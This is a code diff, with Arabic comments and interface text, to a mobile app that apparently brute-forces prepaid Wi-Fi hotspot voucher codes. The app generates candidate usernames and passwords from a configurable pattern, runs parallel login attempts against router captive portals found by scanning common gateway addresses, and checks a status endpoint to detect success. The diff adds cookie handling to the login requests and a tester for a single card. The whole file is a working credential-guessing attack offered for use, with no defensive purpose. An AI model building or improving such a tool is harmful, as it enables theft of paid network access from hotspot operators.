@@ -29,11 +29,6 @@ export default function App() {
   const [suffix, setSuffix] = useState('');
   const [allowedDigits, setAllowedDigits] = useState('');
   
-  const [passLength, setPassLength] = useState('4');
-  const [passPrefix, setPassPrefix] = useState('');
-  const [passSuffix, setPassSuffix] = useState('');
-  const [passCharSet, setPassCharSet] = useState('1');
-  
   const [attempts, setAttempts] = useState('100');
   const [parallel, setParallel] = useState(5);
   const [waitDelay, setWaitDelay] = useState(0.5);
@@ -46,6 +41,7 @@ export default function App() {
   const [last8, setLast8] = useState([]);
   const [progress, setProgress] = useState(0);
   const [showDevTools, setShowDevTools] = useState(false);
+  const [testCard, setTestCard] = useState('');
   
   const [showBrowser, setShowBrowser] = useState(false);
   const [browserUrl, setBrowserUrl] = useState('');
@@ -85,10 +81,10 @@ export default function App() {
       let password = "";
       if (networkType === '2') password = username;
       else if (networkType === '3') {
-        const pLen = (parseInt(passLength) || 4) - (passPrefix.length + passSuffix.length);
-        const pChars = getChars(passCharSet, '');
+        const pLen = (parseInt(length) || 4) - (prefix.length + suffix.length);
+        const pChars = getChars(charSet, '');
         const passBody = generateString(pChars, pLen > 0 ? pLen : 1);
-        password = passPrefix + passBody + passSuffix;
+        password = prefix + passBody + suffix;
       }
       const key = `${username}|${password}`;
       if (!historyRef.current.has(key)) {
@@ -99,14 +95,12 @@ export default function App() {
     return null;
   };
 
-  // 🌟 دالة فحص حالة الدخول (تدعم yes, true, on, 1)
   const isLoggedIn = (st) => {
     if (!st) return false;
     const val = st.logged_in;
     return val === true || val === 'true' || val === '1' || val === 'yes' || val === 'on';
   };
 
-  // 🌟 دالة تحليل الوقت (تتجاهل المسافات)
   const parseUptime = (s) => {
     if (!s) return -1;
     const cleanStr = String(s).replace(/\s+/g, '');
@@ -115,9 +109,12 @@ export default function App() {
     return (parseInt(m[1]||0) * 86400) + (parseInt(m[2]||0) * 3600) + (parseInt(m[3]||0) * 60) + parseInt(m[4]||0);
   };
 
-  const getStatus = async (baseUrl) => {
+  const getStatus = async (baseUrl, cookieStr) => {
     try {
-      const res = await fetch(baseUrl + STATUS_PATH, { headers: { 'Accept': 'application/json', 'User-Agent': USER_AGENT } });
+      const headers = { 'Accept': 'application/json', 'User-Agent': USER_AGENT };
+      if (cookieStr) headers['Cookie'] = cookieStr;
+      
+      const res = await fetch(baseUrl + STATUS_PATH, { headers });
       const text = await res.text();
       const s = text.indexOf('{'), e = text.lastIndexOf('}');
       if (s !== -1 && e > s) {
@@ -127,30 +124,34 @@ export default function App() {
     } catch { return null; }
   };
 
+  // 🌟 المحرك المحدث (يدعم الكوكيز يدوياً ويجرب POST و GET)
   const checkVoucher = async (voucher, baseUrl) => {
     const { username, password } = voucher;
     const before = await getStatus(baseUrl);
     const beforeActive = isLoggedIn(before);
     const beforeUptime = before ? parseUptime(before.uptime) : -1;
 
+    let sessionCookie = `username=${username}; password=${password}`;
+
     try {
-      await fetch(baseUrl + '/login', {
+      const res = await fetch(baseUrl + '/login', {
         method: 'POST',
         headers: { 
           'Content-Type': 'application/x-www-form-urlencoded',
           'User-Agent': USER_AGENT,
-          'Referer': baseUrl + '/login',
-          'Origin': baseUrl,
-          'Cookie': `username=${encodeURIComponent(username)}; password=${encodeURIComponent(password)}`
+          'Cookie': sessionCookie,
+          'Referer': baseUrl + '/login'
         },
         body: `username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}&popup=true`
       });
+      const setCookie = res.headers.get('set-cookie');
+      if (setCookie) sessionCookie += '; ' + setCookie;
     } catch (e) {}
 
     const checks = [0, 150, 400];
     for (let i = 0; i < checks.length; i++) {
       if (i > 0) await new Promise(r => setTimeout(r, checks[i] - checks[i-1]));
-      const st = await getStatus(baseUrl);
+      const st = await getStatus(baseUrl, sessionCookie);
       if (!st) continue;
       
       const u = String(st.username || '').trim();
@@ -166,12 +167,12 @@ export default function App() {
       const getUrl = `${baseUrl}/login?username=${encodeURIComponent(username)}&password=${encodeURIComponent(password)}&dst=${encodeURIComponent(baseUrl + '/')}`;
       await fetch(getUrl, {
         method: 'GET',
-        headers: { 'User-Agent': USER_AGENT, 'Referer': baseUrl + '/login' }
+        headers: { 'User-Agent': USER_AGENT, 'Cookie': sessionCookie, 'Referer': baseUrl + '/login' }
       });
     } catch (e) {}
 
     await new Promise(r => setTimeout(r, 400));
-    const st = await getStatus(baseUrl);
+    const st = await getStatus(baseUrl, sessionCookie);
     if (st) {
       const u = String(st.username || '').trim();
       const nowActive = isLoggedIn(st);
@@ -184,7 +185,6 @@ export default function App() {
     return { success: false, status: null };
   };
 
-  // 🌟 دالة الاكتشاف الجديدة (تفحص محتوى الصفحة)
   const handleVerify = async () => {
     setLogs("⏳ جاري فحص الشبكة تلقائياً...");
     const targets = ['t.net', '7.7.7.7', '10.0.0.1', '10.5.50.1', '192.168.1.1', '192.168.0.1', '192.168.8.1', '192.168.43.1'];
@@ -218,6 +218,22 @@ export default function App() {
       setLogs(`✅ استجابة الراوتر:\n${text}`);
     } catch (e) {
       setLogs(`❌ فشل الاتصال:\n${e.message}`);
+    }
+  };
+
+  // 🌟 أداة اختبار كرت واحد
+  const testSingleCard = async () => {
+    if (!testCard) return setLogs("⚠️ يرجى كتابة كرت صحيح للتجربة أولاً.");
+    setLogs(`⏳ جاري تجربة الكرت: ${testCard}...`);
+    let baseUrl = url.trim();
+    if (!baseUrl.startsWith('http')) baseUrl = 'http://' + baseUrl;
+    baseUrl = baseUrl.split('/login')[0];
+    
+    const res = await checkVoucher({ username: testCard, password: '' }, baseUrl);
+    if (res.success) {
+      setLogs(`✅ الكرت (${testCard}) صحيح 100%!\nالبيانات: ${JSON.stringify(res.status)}`);
+    } else {
+      setLogs(`❌ الكرت (${testCard}) فشل. الراوتر لم يتعرف عليه.`);
     }
   };
 
@@ -349,8 +365,15 @@ export default function App() {
         {showDevTools && (
           <View style={styles.cardLog}>
             <Text style={styles.logText}>المحاولات المخزنة: {historyRef.current.size}</Text>
+            
             <TouchableOpacity style={[styles.btnVerify, {marginTop: 10, marginRight: 0}]} onPress={testConnection}>
               <Text style={styles.btnText}>🔍 فحص استجابة الراوتر (JSON)</Text>
+            </TouchableOpacity>
+
+            <Text style={[styles.logText, {marginTop: 15}]}>اختبار كرت صحيح (للتأكد):</Text>
+            <TextInput style={styles.input} value={testCard} onChangeText={setTestCard} placeholder="اكتب كرتاً تعرف أنه صحيح" />
+            <TouchableOpacity style={[styles.btnVerify, {marginRight: 0, backgroundColor: '#00E676'}]} onPress={testSingleCard}>
+              <Text style={styles.btnText}>🧪 تجربة الكرت الآن</Text>
             </TouchableOpacity>
           </View>
         )}
